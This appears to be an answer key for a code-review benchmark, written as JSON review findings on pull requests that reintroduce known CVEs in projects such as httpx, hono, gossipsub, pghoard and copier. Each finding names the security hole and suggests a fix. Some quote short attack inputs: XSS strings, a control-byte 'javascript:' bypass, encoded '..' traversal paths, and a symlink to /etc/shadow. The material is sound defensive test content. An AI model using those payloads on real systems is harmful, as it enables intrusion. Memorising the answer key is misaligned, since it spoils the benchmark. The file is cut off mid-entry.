+    "issue_content": "The `before_request` hook that checked `request.host` against `127.0.0.1:{port}` and `localhost:{port}` was removed, and the PR description doesn't mention it. That check was the only protection against DNS rebinding. Without it, a malicious web page can rebind its hostname to 127.0.0.1 and use the victim's browser to call the dashboard API. The dashboard exposes project, config and log data, and it may also expose shutdown or other state-changing endpoints. If `host` is a non-loopback address, any Host header is now accepted as well. Restore the check unless the removal is intentional and replaced by another protection.\n",
+    "start_line": 779,
+    "end_line": 779,
+    "existing_code": "self._app.run(host=host, port=port, debug=False, use_reloader=False, threaded=True)\n",
+    "improved_code": "@self._app.before_request\ndef check_host() -> None:\n    allowed = {f\"127.0.0.1:{port}\", f\"localhost:{port}\"}\n    if request.host not in allowed:\n        abort(403)\n\nself._app.run(host=host, port=port, debug=False, use_reloader=False, threaded=True)\n"
+   },
+   {
+    "relevant_file": "src/serena/project.py\n",
+    "issue_header": "Ignore Bypass\n",
+    "issue_content": "`_is_ignored_relative_path` now returns `False` for a path that does not exist, and `validate_relative_path` is documented to allow such paths. A path that matches an ignore pattern (for example `.git/...`, `node_modules/...` or a gitignored file) is therefore treated as not ignored whenever it doesn't exist yet. With `require_not_ignored=True`, editing or creating tools can then write new files into ignored locations, which was previously rejected with `FileNotFoundError`. The pattern match could still be applied to non-existent paths, and the existence check could be limited to the file-type and source-file logic that needs the filesystem.\n",
+    "start_line": 210,
+    "end_line": 212
+   },
+   {
+    "relevant_file": "src/serena/project.py\n",
+    "issue_header": "Behavior Change\n",
+    "issue_content": "The `FileNotFoundError` contract was removed. Callers of `validate_relative_path` or `is_ignored_path` may have relied on it to reject missing paths, for example read, search or list tools that only meant to handle existing files. They now get a successful validation and fail later with a different error, or silently treat a missing path as valid. The PR shows no updated callers or tests for this.\n",
+    "start_line": 286,
+    "end_line": 292
+   }
+  ],
+  "security_concerns": "DNS rebinding / missing host validation: the `check_host` `before_request` guard on the local dashboard is removed, so the Flask server accepts requests with any `Host` header. A malicious website can rebind its domain to 127.0.0.1 and read from or call the local dashboard API from the user's browser. Also, non-existent paths are no longer subject to ignore-pattern checks, which could let tools create files in ignored directories.\n"
+ },
+ "revert-cve-2026-84380-httpx-transfer-encoding": {
+  "estimated_effort_to_review_[1-5]": 3,
+  "relevant_tests": "No\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "src/httpx2/httpx2/_models.py\n",
+    "issue_header": "Conflicting Headers\n",
+    "issue_content": "The rule that skipped the default `Content-Length` when `Transfer-Encoding` was set explicitly was removed. A request with a streaming or generator body and an explicit `Transfer-Encoding: chunked` header may now also receive a default `Content-Length`. Sending both headers is invalid HTTP/1.1 and can cause request-smuggling or parsing errors on the server. Only the opposite direction (skipping `Transfer-Encoding` when `Content-Length` is set) is still handled.\n",
+    "start_line": 454,
+    "end_line": 458,
+    "existing_code": "for key, value in default_headers.items():\n    # Ignore Transfer-Encoding if the Content-Length has been set explicitly.\n    if key.lower() == \"transfer-encoding\" and \"Content-Length\" in self.headers:\n        continue\n    self.headers.setdefault(key, value)\n",
+    "improved_code": "for key, value in default_headers.items():\n    # Ignore Content-Length if Transfer-Encoding has been set explicitly.\n    if key.lower() == \"content-length\" and \"Transfer-Encoding\" in self.headers:\n        continue\n    # Ignore Transfer-Encoding if Content-Length has been set explicitly.\n    if key.lower() == \"transfer-encoding\" and \"Content-Length\" in self.headers:\n        continue\n    self.headers.setdefault(key, value)\n"
+   },
+   {
+    "relevant_file": "src/httpx2/httpx2/_transports/wsgi.py\n",
+    "issue_header": "Possible Regression\n",
+    "issue_content": "The block that set `environ[\"CONTENT_LENGTH\"]` from `len(request.content)` when no `Content-Length` header was present was removed. `CONTENT_LENGTH` is now set only if the request carries a `Content-Length` header. A request whose content is buffered but has no `Content-Length` header (for example, one built with a `Transfer-Encoding` header and a bytes body) now reaches the WSGI app with no `CONTENT_LENGTH`. The app then sees an empty or unbounded body. Nothing in the diff shows a replacement mechanism.\n",
+    "start_line": 109,
+    "end_line": 110
+   },
+   {
+    "relevant_file": "src/httpx2/httpx2/_status_codes.py\n",
+    "issue_header": "Behavior Change\n",
+    "issue_content": "The loop now iterates `codes.__members__`, which includes the new deprecated alias names. It therefore creates lowercase attributes such as `codes.request_entity_too_large`. Those names are not in `_DEPRECATED_CODES`, so they no longer emit a `DeprecationWarning`. Before this change, the lowercase deprecated names were absent. The loop also leaks `name` and `code` as module-level globals. Overriding `__getattribute__` on the metaclass also adds a dict lookup to every attribute access on `codes`, including `codes.NOT_FOUND`.\n",
+    "start_line": 188,
+    "end_line": 189,
+    "existing_code": "for name, code in codes.__members__.items():\n    setattr(codes, name.lower(), int(code))\n",
+    "improved_code": "for _code in codes:\n    setattr(codes, _code._name_.lower(), int(_code))\n"
+   }
+  ],
+  "security_concerns": "HTTP request smuggling: removing the check that skips `Content-Length` when `Transfer-Encoding` is explicitly set can produce requests carrying both headers. Servers and proxies that disagree about which header to honor can desync on such requests.\n"
+ },
+ "clean-cve-2026-28794-orpc-hasown": {
+  "estimated_effort_to_review_[1-5]": 2,
+  "relevant_tests": "Yes\n",
+  "key_issues_to_review": [],
+  "security_concerns": "No\n"
+ },
+ "revert-cve-2026-86038-gossipsub-peer-key": {
+  "estimated_effort_to_review_[1-5]": 3,
+  "relevant_tests": "No\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "packages/gossipsub/src/utils/buildRawMessage.ts\n",
+    "issue_header": "Signature Spoofing\n",
+    "issue_content": "The check that the message key derives to the `from` peer id was replaced with a comparison against `fromPeerId.publicKey`, and it is skipped when that is `undefined`. Peer ids whose public key is not embedded (for example RSA, which uses a hashed multihash) have no `publicKey`. For those, any `msg.key` is accepted as long as the signature verifies against it. An attacker can set `from` to a victim's RSA peer id, attach their own key and sign with it, and the message is treated as valid and attributed to the victim. The old `fromPeerId.equals(publicKey.toMultihash().bytes)` check covered this case, so this PR removes it.\n",
+    "start_line": 142,
+    "end_line": 143,
+    "existing_code": "// TODO: Should `fromPeerId.pubKey` be optional?\nif (fromPeerId.publicKey !== undefined && !publicKey.equals(fromPeerId.publicKey)) {\n",
+    "improved_code": "// the message key must derive to the `from` peer id\nif (!fromPeerId.equals(publicKey.toMultihash().bytes)) {\n"
+   },
+   {
+    "relevant_file": "packages/protocol-autonat-v2/src/client.ts\n",
+    "issue_header": "Stale Tally\n",
+    "issue_content": "The `verifying` event is emitted before `results.success++` and `results.failure++`. The `success` and `failure` values in the event therefore leave out the result that triggered it. The first successful dial reports `success: 0`. The docs in `index.ts` say the event carries the running tally for each peer's contribution. Listeners will always see counts one behind. The `E_DIAL_BACK_ERROR` branch emits no event at all, although the docs say one is emitted as each peer contributes.\n",
+    "start_line": 558,
+    "end_line": 559,
+    "existing_code": "this.emitReachabilityEvent(results, 'verifying')\nresults.success++\n",
+    "improved_code": "results.success++\nthis.emitReachabilityEvent(results, 'verifying')\n"
+   },
+   {
+    "relevant_file": "packages/protocol-autonat-v2/src/client.ts\n",
+    "issue_header": "Stale Tally\n",
+    "issue_content": "On the dial error path, `verifying` is emitted before `results.failure++`, so the reported `failure` count lags by one. This is the same ordering problem as the success path.\n",
+    "start_line": 569,
+    "end_line": 570,
+    "existing_code": "this.emitReachabilityEvent(results, 'verifying')\nresults.failure++\n",
+    "improved_code": "results.failure++\nthis.emitReachabilityEvent(results, 'verifying')\n"
+   }
+  ],
+  "security_concerns": "Authentication bypass: in `validateToRawMessage` the check that `msg.key` derives to the `from` peer id is skipped when `fromPeerId.publicKey` is `undefined`. This applies to peer ids that do not embed their public key, such as RSA. An attacker can publish a message with a victim's RSA peer id in `from`, their own key in `key`, and a valid signature from that key. The message is accepted as signed by the victim.\n"
+ },
+ "revert-cve-2026-71850-hono-jsx-memo-shared": {
+  "estimated_effort_to_review_[1-5]": 3,
+  "relevant_tests": "No\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "src/jsx/base.ts\n",
+    "issue_header": "Shared Memo Cache\n",
+    "issue_content": "`computed` and `prevProps` are created once per `memo()` call, not per component instance. Every place the memoized component is rendered shares one cache. Two instances with shallow-equal props then get the same cached result, even if the output depends on something other than props, such as context, a hook or a different parent. Instance A can return instance B's stale output. Output is also never invalidated when props stay equal but the component's inputs change. Separately, a component that returns a falsy value (`null`, `''`, `0`) is re-run on every call because of `||=`.\n",
+    "start_line": 387,
+    "end_line": 394
+   },
+   {
+    "relevant_file": "src/jsx/hooks/index.ts\n",
+    "issue_header": "Server Snapshot Reused\n",
+    "issue_content": "The old code decided once, in the initial `useState`, whether to use `getServerSnapshot`, and then switched to `getSnapshot()` after mount. The new code re-evaluates `buildData[0][4] && getServerSnapshot` on every render. If that flag is still true on later re-renders, such as ones triggered by `setVersion` after hydration, the hook keeps returning `getServerSnapshot()`. The store's real value is then never reflected, and the hook may loop on the mismatch check in the effect. The server-snapshot choice should be fixed on the first render, for example with a ref or state.\n",
+    "start_line": 411,
+    "end_line": 412
+   },
+   {
+    "relevant_file": "src/jsx/hooks/index.ts\n",
+    "issue_header": "Missed Updates\n",
+    "issue_content": "The re-render is triggered by `setVersion` only, and the returned value is recomputed from `getSnapshot()` during render. The subscribe effect depends on `[subscribe]` only. If `subscribe` changes, there is a window between render and effect flush where the old subscription stays active and the new one is not yet in place. The comment says this is intended, but the old subscription's `update` closure still calls `setVersion` with the old store, which can cause extra renders from a stale store. A store change between render and effect is caught only by the single `Object.is` check.\n",
+    "start_line": 420,
+    "end_line": 428
+   }
+  ],
+  "security_concerns": "No\n"
+ },
+ "revert-cve-2026-29045-hono-static-decode": {
+  "estimated_effort_to_review_[1-5]": 3,
+  "relevant_tests": "No\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "src/middleware/serve-static/index.ts\n",
+    "issue_header": "Behavior Regression\n",
+    "issue_content": "`tryDecodeURI` is replaced with `decodeURIComponent`. `decodeURIComponent` throws on malformed percent-encoding such as `%E0%A4%A`, and the surrounding `catch` treats that as a bad request. Previously these paths were decoded as far as possible. A request for a file whose name contains a stray `%` or invalid UTF-8 now fails instead of being served. `decodeURIComponent` also decodes reserved characters (`%2F`, `%3F`, `%23`) that `decodeURI` leaves encoded, so the filename can gain extra path separators. The `..` check still runs after decoding, so traversal is still caught, but the mapping from URL to file changes.\n",
+    "start_line": 65,
+    "end_line": 65,
+    "existing_code": "filename = decodeURIComponent(c.req.path)\n",
+    "improved_code": "filename = tryDecodeURI(c.req.path)\n"
+   },
+   {
+    "relevant_file": "src/utils/url.ts\n",
+    "issue_header": "Removed Export\n",
+    "issue_content": "`tryDecodeURI` loses its `export`, so it becomes a module-private constant that nothing in the shown code uses. Any other module that imports `tryDecodeURI` from `utils/url` will fail to compile. Unused-local lint or `noUnusedLocals` settings may also flag it. The JSDoc above it still documents it as a public helper.\n",
+    "start_line": 104,
+    "end_line": 104,
+    "existing_code": "const tryDecodeURI = (str: string) => tryDecode(str, decodeURI)\n",
+    "improved_code": "export const tryDecodeURI = (str: string) => tryDecode(str, decodeURI)\n"
+   }
+  ],
+  "security_concerns": "No\n"
+ },
+ "revert-cve-2026-106491-backstage-proxy-path": {
+  "estimated_effort_to_review_[1-5]": 3,
+  "relevant_tests": "No\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "plugins/proxy-backend/src/service/router.ts\n",
+    "issue_header": "Removed Path Traversal Guard\n",
+    "issue_content": "The middleware that rejected proxied request URLs containing `..` segments (including percent-encoded and backslash variants) is deleted from `configureMiddlewares`. Nothing in the diff replaces it. A request such as `/api/proxy/<route>/%2e%2e/admin` now reaches `buildMiddleware` and can be forwarded to the upstream target. That upstream may normalize the path and expose resources outside the configured proxy prefix. The change is unrelated to the PR's stated purpose and the mkdocs change, and it removes a security control. If the guard is redundant, the PR should say where traversal is now handled and add a test. Otherwise the guard should stay.\n",
+    "start_line": 349,
+    "end_line": 351
+   },
+   {
+    "relevant_file": "plugins/techdocs-node/src/stages/generate/mkdocsPatchers.ts\n",
+    "issue_header": "Security Allowlist Widening\n",
+    "issue_content": "`pymdownx.snippets` is now exempted from the colon-based sanitization, which was there to block Python-importable extension paths. This extension reads files from the filesystem when a markdown file uses `--8<--` includes. With its config reset to `{}`, `base_path` defaults to the mkdocs working directory, which is the checked-out repo root and not just `docs_dir`. Untrusted docs authors can therefore embed files outside the docs directory (for example `mkdocs.yml` or other repo files) into rendered output. Please confirm this is acceptable for the threat model, or restrict `base_path` to the docs directory when enabling it.\n",
+    "start_line": 311,
+    "end_line": 313
+   }
+  ],
+  "security_concerns": "Path traversal / reduced input validation: the proxy backend no longer rejects request URLs containing `..` segments, so crafted paths may escape the intended proxy route prefix on the upstream. In addition, the TechDocs sanitizer now permits `pymdownx.snippets`, which can include local files from the repo working directory into generated docs.\n"
+ },
+ "clean-cve-2025-49619-skyvern-jinja-sandbox": {
+  "estimated_effort_to_review_[1-5]": 2,
+  "relevant_tests": "No\n",
+  "key_issues_to_review": [],
+  "security_concerns": "No\n"
+ },
+ "revert-cve-2026-142611-laravel-wildcard-empty-key": {
+  "estimated_effort_to_review_[1-5]": 3,
+  "relevant_tests": "No\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "src/Illuminate/Validation/ValidationData.php\n",
+    "issue_header": "Behavior Change\n",
+    "issue_content": "The wildcard pattern changes from `[^\\.]*` to `[^\\.]+`. Wildcards no longer match empty-string keys. Input like `['' => ...]` or a key such as `foo.` then fails to expand for rules like `foo.*.bar`, so those items skip validation. This change has nothing to do with the exists/unique refactor and nothing in the PR mentions it.\n",
+    "start_line": 58,
+    "end_line": 58,
+    "existing_code": "$pattern = str_replace('\\*', '[^\\.]+', preg_quote($attribute, '/'));\n",
+    "improved_code": "$pattern = str_replace('\\*', '[^\\.]*', preg_quote($attribute, '/'));\n"
+   },
+   {
+    "relevant_file": "src/Illuminate/Validation/Validator.php\n",
+    "issue_header": "Behavior Change\n",
+    "issue_content": "`getExplicitKeys` now uses `([^\\.]+)` instead of `([^\\.]*)`. Attributes whose wildcard segment is an empty key no longer match, so the explicit keys come back empty. Placeholder replacement and `getPrimaryAttribute` lookups then misbehave for those attributes. The change is unrelated to the PR's stated purpose. It is also inconsistent if only one of the two wildcard regexes in the validation code is changed.\n",
+    "start_line": 752,
+    "end_line": 752,
+    "existing_code": "$pattern = str_replace('\\*', '([^\\.]+)', preg_quote($this->getPrimaryAttribute($attribute), '/'));\n",
+    "improved_code": "$pattern = str_replace('\\*', '([^\\.]*)', preg_quote($this->getPrimaryAttribute($attribute), '/'));\n"
+   },
+   {
+    "relevant_file": "src/Illuminate/Validation/Rules/DatabaseRule.php\n",
+    "issue_header": "Possible Bug\n",
+    "issue_content": "`queryConditions()` writes each where into `$conditions[$column]`, so a later where on the same column overwrites an earlier one. For example, `->where('type', 'a')->whereNot('type', 'b')` keeps only the last condition when the rule is passed as an object. The previous string-based path had the same keyed behavior. But `ValidationRuleParser` now keeps the rule as an object, and the string round trip is skipped whenever `queryConditions()` is non-empty. Conditions that used to be preserved can therefore be lost.\n",
+    "start_line": 246,
+    "end_line": 246
+   },
+   {
+    "relevant_file": "src/Illuminate/Validation/ValidationRuleParser.php\n",
+    "issue_header": "Behavior Change\n",
+    "issue_content": "The early return now depends on `queryConditions()`, which is non-empty for plain `where`/`whereNot`/`whereNull` rules. Previously only rules with callbacks (`using`) were returned as objects, and plain rules were compiled to strings. `Exists`/`Unique` rules with simple wheres now take the object path. This changes how they are parsed and cached, for example when they are used with `sometimes` or wildcard rule expansion. Nothing in the diff covers this.\n",
+    "start_line": 137,
+    "end_line": 138
+   }
+  ],
+  "security_concerns": "No\n"
+ },
+ "revert-cve-2026-91110-sanitiser-control-bytes": {
+  "estimated_effort_to_review_[1-5]": 3,
+  "relevant_tests": "No\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "src/Core/XssSanitiser.php\n",
+    "issue_header": "Security Regression\n",
+    "issue_content": "The raw attribute value is now matched against the dangerous-scheme regex, and the removed `normaliseAttributeContent()` step is gone. That step stripped control characters that browsers ignore in URLs and replaced invalid UTF-8. Without it, `src`, `href`, `data` and `lowsrc` values such as `ja\\x01vascript:alert(1)` or `\\x01javascript:...` no longer match the regex. The attribute is then kept and a browser strips the control character and runs the script, so this is an XSS bypass. A value with invalid UTF-8 also makes `preg_match` with the `u` modifier return false, which skips detection entirely. Restore the normalisation, or add an equivalent step, before running the regex.\n",
+    "start_line": 188,
+    "end_line": 189,
+    "existing_code": "$attrContent = $element->getAttribute($dangerAttribute);\nif (preg_match($regex, $attrContent)) {\n",
+    "improved_code": "$attrContent = $element->getAttribute($dangerAttribute);\n$attrContent = mb_convert_encoding($attrContent, 'UTF-8', 'UTF-8');\n$attrContent = preg_replace('#[\\x00-\\x08\\x0E-\\x1F\\x7F]#u', '', $attrContent) ?? $attrContent;\nif (preg_match($regex, $attrContent)) {\n"
+   }
+  ],
+  "security_concerns": "Cross-site scripting (XSS) sanitiser bypass: `stripAttributeContents()` no longer normalises attribute values before scheme detection. A payload such as `<a href=\"ja&#x01;vascript:alert(1)\">` or an `href` with a leading control character, or one containing invalid UTF-8, avoids the `javascript:` check and is left in the output. Browsers ignore those control characters when parsing the URL and then execute the script.\n"
+ },
+ "revert-cve-2025-24362-codeql-debug-artifacts": {
+  "estimated_effort_to_review_[1-5]": 2,
+  "relevant_tests": "No\n",
+  "key_issues_to_review": [],
+  "security_concerns": "No\n"
+ },
+ "revert-cve-2026-119203-pypdf-xref-eof": {
+  "estimated_effort_to_review_[1-5]": 3,
+  "relevant_tests": "No\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "pypdf/_text_extraction/_layout_mode/_text_state_manager.py\n",
+    "issue_header": "Possible Bug\n",
+    "issue_content": "`top` is a plain dict (`{\"a\":..., \"is_text\":..., ...}`), but it is passed as the second matrix to `mult`, which indexes matrices by integer position. This will raise `KeyError` (or use the wrong values). The first argument `list(new_child.values())` also holds 8 items, because it includes the `is_text` and `is_render` flags. Any content stream with two consecutive `Tm`/`Td` operators that reach this merge branch will fail or produce a corrupted matrix. Pass only the six numeric values of each matrix, for example `[top[k] for k in \"abcdef\"]`.\n",
+    "start_line": 211,
+    "end_line": 211,
+    "existing_code": "combined = mult(list(new_child.values()), top)\n",
+    "improved_code": "keys = (\"a\", \"b\", \"c\", \"d\", \"e\", \"f\")\ncombined = mult([new_child[k] for k in keys], [top[k] for k in keys])\n"
+   },
+   {
+    "relevant_file": "pypdf/_text_extraction/_layout_mode/_text_state_manager.py\n",
+    "issue_header": "Behavior Change\n",
+    "issue_content": "`add_tm` is also used for operators such as `Tm`, which set an absolute matrix rather than concatenating with the previous one. Multiplying the new matrix by the earlier text matrix when both are non-render text entries gives wrong positions for text after consecutive `Tm` operators. Merging also removes stack entries that the unchanged pop/reset logic may expect, so the stack depth no longer matches the number of operators seen. Layout-mode output can shift or lose text. The previous behavior of pushing a new child is correct and should be kept unless merging is limited to relative `Td`-style operands.\n",
+    "start_line": 208,
+    "end_line": 214
+   },
+   {
+    "relevant_file": "pypdf/_reader.py\n",
+    "issue_header": "Infinite Loop\n",
+    "issue_content": "The stuck-position check was removed. When `trailer_tag` is not `b\"trailer\"`, the parser seeks back 7 bytes and loops to `read_object` again. On a malformed xref table where the data at that position does not advance the parse (for example garbage that `read_object` consumes without moving past the same offset), the `while True` loop can repeat forever. The old code raised `PdfReadError` on a repeated position. This turns a handled error on a corrupted PDF into a hang, which is a denial-of-service risk for untrusted files.\n",
+    "start_line": 1189,
+    "end_line": 1193
+   },
+   {
+    "relevant_file": "pypdf/_reader.py\n",
+    "issue_header": "Removed Guard\n",
+    "issue_content": "Removing `previous_position` here drops the only state that let the xref loop detect that it is not progressing. Nothing else in this loop bounds the number of iterations, so the `while True` loop now depends entirely on the input stream advancing.\n",
+    "start_line": 1074,
+    "end_line": 1075
+   }
+  ],
+  "security_concerns": "Denial of service: removing the repeated-position check in the xref table parsing loop lets a crafted or corrupted PDF make `PdfReader` loop forever instead of raising `PdfReadError`.\n"
+ },
+ "revert-cve-2026-55516-snipeit-maintenance-reparent": {
+  "estimated_effort_to_review_[1-5]": 3,
+  "relevant_tests": "No\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "app/Http/Controllers/Api/MaintenancesController.php\n",
+    "issue_header": "Access Control Regression\n",
+    "issue_content": "The PR removes the check that a changed `asset_id` points to an asset the user can access, and it also stops excluding `asset_id` from mass assignment. `fill($request->all())` now lets a user in one company send `asset_id` for another company's asset. The maintenance is then moved to that asset. This breaks multi-company isolation through the update endpoint. If `asset_id` is not fillable, a changed asset is silently ignored instead.\n",
+    "start_line": 282,
+    "end_line": 282,
+    "existing_code": "$maintenance->fill($request->all());\n",
+    "improved_code": "if ($request->filled('asset_id') && (int) $request->input('asset_id') !== $maintenance->asset_id) {\n    $newAsset = Asset::find($request->input('asset_id'));\n\n    if (! $newAsset || ! Company::isCurrentUserHasAccess($newAsset)) {\n        return response()->json(Helper::formatStandardApiResponse('error', null, trans('general.item_not_found', ['item_type' => trans('general.asset'), 'id' => $request->input('asset_id')])));\n    }\n}\n\n$maintenance->fill($request->all());\n"
+   },
+   {
+    "relevant_file": "app/Http/Controllers/Api/MaintenancesController.php\n",
+    "issue_header": "Possible Bug\n",
+    "issue_content": "The company access check now runs before the null-asset check. If the maintenance's asset is deleted or missing, `Company::isCurrentUserHasAccess(null)` is called with null. Depending on its implementation it can throw a TypeError or return true, so the \"item not found\" response is not reliably reached. The null check should come first, as it did before.\n",
+    "start_line": 273,
+    "end_line": 280,
+    "existing_code": "if (! Company::isCurrentUserHasAccess($maintenance->asset)) {\n    return response()->json(Helper::formatStandardApiResponse('error', null, trans('general.action_permission_denied', ['item_type' => trans('admin/maintenances/general.maintenance'), 'id' => $id, 'action' => trans('general.edit')])));\n}\n\n// The asset this miantenance is attached to is not valid or has been deleted\nif (! $maintenance->asset) {\n    return response()->json(Helper::formatStandardApiResponse('error', null, trans('general.item_not_found', ['item_type' => trans('general.asset'), 'id' => $id])));\n}\n",
+    "improved_code": "// The asset this maintenance is attached to is not valid or has been deleted\nif (! $maintenance->asset) {\n    return response()->json(Helper::formatStandardApiResponse('error', null, trans('general.item_not_found', ['item_type' => trans('general.asset'), 'id' => $id])));\n}\n\nif (! Company::isCurrentUserHasAccess($maintenance->asset)) {\n    return response()->json(Helper::formatStandardApiResponse('error', null, trans('general.action_permission_denied', ['item_type' => trans('admin/maintenances/general.maintenance'), 'id' => $id, 'action' => trans('general.edit')])));\n}\n"
+   }
+  ],
+  "security_concerns": "Broken access control: `MaintenancesController::update` now calls `fill($request->all())` with no check on `asset_id`. A user from company A can reassign a maintenance to an asset from company B. The user can also use the endpoint to reach assets they cannot manage. The removed validation should be restored.\n"
+ },
+ "revert-cve-2025-55214-copier-render-destination": {
+  "estimated_effort_to_review_[1-5]": 3,
+  "relevant_tests": "No\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "copier/_main.py\n",
+    "issue_header": "Path Traversal\n",
+    "issue_content": "The check that rejected rendered destination paths resolving outside the destination directory (and raised `ForbiddenPathError`) was removed, and nothing replaces it. A template whose path templates render to something like `../../outside.txt`, or to an absolute path (for example from an answer value used in a filename), can now write or overwrite files outside the project root. This is a security regression, since users generate from templates they may not fully trust. The related `cwd` variable and `ForbiddenPathError` class were removed too, so the guard is gone entirely.\n",
+    "start_line": 722,
+    "end_line": 723
+   },
+   {
+    "relevant_file": "copier/_main.py\n",
+    "issue_header": "Behavior Change\n",
+    "issue_content": "`pathjoin` used to go through `PurePosixPath`, `PureWindowsPath` or `PurePath`, which normalize the result. It now does a plain `separator.join(path)`. Inputs such as `pathjoin(\"a/\", \"b\")` now give `a//b` instead of `a/b`. Empty segments leave stray separators. In `windows` mode a segment containing `/` is no longer converted to `\\`. In both modes an absolute later segment no longer replaces the earlier ones. Templates that rely on `pathjoin` to produce clean paths will render different, possibly invalid, output.\n",
+    "start_line": 686,
+    "end_line": 686
+   }
+  ],
+  "security_concerns": "Path traversal: the removed `ForbiddenPathError` check in `_render_template` was the only guard against rendered destination paths escaping the destination directory. With it gone, a template can write files outside the project root via `..` segments or absolute paths in rendered file or directory names.\n"
+ },
+ "revert-cve-2025-46349-yeswiki-attach-xss": {
+  "estimated_effort_to_review_[1-5]": 3,
+  "relevant_tests": "No\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "tools/attach/libs/attach.lib.php\n",
+    "issue_header": "Reflected XSS\n",
+    "issue_content": "`showUploadForm` now takes `$_GET['file']` raw and writes it into the HTML, both in the `<h3>` and in the hidden `file` input's `value=\"...\"`. The previous `FILTER_SANITIZE_FULL_SPECIAL_CHARS` and `realpath` handling, and the empty-value check, are all gone. A crafted link such as `?file=\"><script>...</script>` runs script in the victim's session. The same raw value is also posted back as the hidden `file` field and used by `performUpload`.\n",
+    "start_line": 726,
+    "end_line": 728,
+    "existing_code": "$this->file = $_GET['file'];\necho '<h3>' . _t('ATTACH_UPLOAD_FORM_FOR_FILE') . ' ' . $this->file . \"</h3>\\n\";\n",
+    "improved_code": "$this->file = filter_input(INPUT_GET, 'file', FILTER_SANITIZE_FULL_SPECIAL_CHARS);\nif (empty($this->file)) {\n    echo '<div class=\"alert alert-danger\">No valid filename</div>';\n    return;\n}\necho '<h3>' . _t('ATTACH_UPLOAD_FORM_FOR_FILE') . ' ' . htmlspecialchars($this->file) . \"</h3>\\n\";\n"
+   },
+   {
+    "relevant_file": "tools/attach/libs/attach.lib.php\n",
+    "issue_header": "Removed Sanitization\n",
+    "issue_content": "`CheckParams` no longer applies `htmlspecialchars` to the `attachfile` and `file` action parameters. `$this->file` is later used to build output and file paths, so a page author can inject markup or path-like values that were previously escaped.\n",
+    "start_line": 408,
+    "end_line": 410,
+    "existing_code": "$this->file = $this->wiki->GetParameter('attachfile');\nif (empty($this->file)) {\n    $this->file = $this->wiki->GetParameter('file');\n",
+    "improved_code": "$this->file = htmlspecialchars($this->wiki->GetParameter('attachfile'));\nif (empty($this->file)) {\n    $this->file = htmlspecialchars($this->wiki->GetParameter('file'));\n"
+   },
+   {
+    "relevant_file": "tools/attach/libs/attach.lib.php\n",
+    "issue_header": "Possible Bug\n",
+    "issue_content": "The `?? ''` fallback was dropped from `$pathinfo['extension']`. An uploaded filename with no extension (for example `file`) now triggers an \"Undefined array key\" warning, and `strtolower(null)` is deprecated in PHP 8.1 and later. The warning can break the page output, or the request when warnings are converted to exceptions.\n",
+    "start_line": 744,
+    "end_line": 744,
+    "existing_code": "$ext = strtolower($pathinfo['extension']);\n",
+    "improved_code": "$ext = strtolower($pathinfo['extension'] ?? '');\n"
+   },
+   {
+    "relevant_file": "tools/lang/actions/translation.php\n",
+    "issue_header": "Unescaped Output\n",
+    "issue_content": "When no flag file exists, `$img` is set to the raw `destination` action parameter and echoed into the anchor body without escaping. Markup in the parameter, for example `destination=\"<script>...\"`, is rendered as HTML. The flag-file lookup on the line above also concatenates the unvalidated parameter into a filesystem path.\n",
+    "start_line": 13,
+    "end_line": 13,
+    "existing_code": "$img = $destination; // we are using the iso code if no flag available\n",
+    "improved_code": "$img = htmlspecialchars($destination, ENT_QUOTES); // we are using the iso code if no flag available\n"
+   },
+   {
+    "relevant_file": "tools/lang/actions/translation.php\n",
+    "issue_header": "Missing Early Exit\n",
+    "issue_content": "When `destination` is empty, the code prints the error message but carries on. It then builds a link with an empty `lang`, so an empty flag path, a broken anchor and a nonsense `lang=` query are rendered after the error text. The code needs to stop after the message.\n",
+    "start_line": 6,
+    "end_line": 8,
+    "existing_code": "if (empty($destination)) {\n    echo _t('LANG_DESTINATION_REQUIRED');\n}\n",
+    "improved_code": "if (empty($destination)) {\n    echo _t('LANG_DESTINATION_REQUIRED');\n    return;\n}\n"
+   }
+  ],
+  "security_concerns": "Cross-site scripting: `showUploadForm` in `attach.lib.php` outputs the raw `$_GET['file']` into the page body and into a hidden input attribute, after the sanitization was removed. The `translation.php` action also echoes the unescaped `destination` parameter when no flag image exists, and `CheckParams` no longer escapes the `attachfile` and `file` parameters.\n"
+ },
+ "revert-cve-2024-56142-pghoard-xlog-symlink": {
+  "estimated_effort_to_review_[1-5]": 2,
+  "relevant_tests": "No\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "pghoard/webserver.py\n",
+    "issue_header": "Security Regression\n",
+    "issue_content": "The symlink and regular-file validation (`_is_valid_xlog_path`) was replaced with a bare `os.path.exists`. `exists` follows symlinks and is also true for directories. A symlink placed in the WAL directory (for example `000000010000000000000001 -> /etc/shadow`, or any file readable by the pghoard user) now passes the check and is read and uploaded to the object store. A directory with a WAL-like name also passes and fails later with a less clear error. The removal looks unrelated to this PR's stated purpose, so it may be unintentional.\n",
+    "start_line": 617,
+    "end_line": 619,
+    "existing_code": "if not os.path.exists(xlog_path):\n    self.server.log.debug(\"xlog_path: %r did not exist, cannot archive, returning 404\", xlog_path)\n    raise HttpResponse(\"N/A\", status=404)\n",
+    "improved_code": "if not os.path.isfile(xlog_path) or os.path.islink(xlog_path):\n    self.server.log.debug(\"xlog_path: %r did not exist or contains symlinks, cannot archive, returning 404\", xlog_path)\n    raise HttpResponse(\"N/A\", status=404)\n"
+   }
+  ],
+  "security_concerns": "Symlink following / arbitrary file read: `get_wal_or_timeline_file` archive handling no longer rejects symlinks in the WAL directory (the `is_file() and not is_symlink()` check was removed). A symlink in the WAL directory pointing to a sensitive file would be archived to the configured object storage.\n"
+ },
+ "revert-cve-2026-32716-scitokens-scope-prefix": {
+  "estimated_effort_to_review_[1-5]": 2,
+  "relevant_tests": "No\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "src/scitokens/scitokens.py\n",
+    "issue_header": "Authorization Bypass\n",
